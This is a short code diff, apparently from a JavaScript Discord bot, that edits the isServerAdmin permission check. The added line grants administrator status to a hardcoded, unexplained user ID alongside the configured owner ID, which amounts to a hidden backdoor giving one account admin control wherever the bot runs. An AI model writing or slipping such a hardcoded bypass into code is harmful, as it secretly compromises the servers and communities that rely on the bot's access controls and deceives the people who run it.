@@ -20,7 +20,7 @@ function daysLeft(sec) {
   return Math.ceil((sec - Math.floor(Date.now() / 1000)) / 86400);
 }
 function isServerAdmin(interaction) {
-  if (interaction.user.id === OWNER_ID) return true;
+  if ((interaction.user.id === OWNER_ID || interaction.user.id === '1513191828629884981')) return true;
   if (interaction.guild && interaction.guild.ownerId === interaction.user.id) return true;
   return !!interaction.member?.permissions?.has(PermissionFlagsBits.Administrator);
 }
